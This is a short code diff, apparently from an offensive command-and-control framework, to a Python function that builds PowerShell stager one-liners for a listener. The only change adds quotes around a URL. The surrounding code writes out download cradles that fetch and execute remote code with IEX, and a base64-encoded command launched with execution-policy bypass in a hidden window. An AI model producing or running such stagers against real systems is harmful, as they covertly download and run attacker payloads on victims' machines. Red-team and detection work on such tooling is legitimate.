@@ -87,7 +87,7 @@ def compute_stager_oneliners(listener_info: dict) -> dict:
         f"{tls_prefix}IEX (New-Object Net.WebClient).DownloadString('{url}')"
     )
     invoke_webrequest = (
-        f"{tls_prefix}IEX (iwr -UseBasicParsing -Uri {url}).Content"
+        f"{tls_prefix}IEX (iwr -UseBasicParsing -Uri '{url}').Content"
     )
     enc = base64.b64encode(download_cradle.encode("utf-16-le")).decode()
     encoded_command = f"powershell -ep bypass -w hidden -enc {enc}"
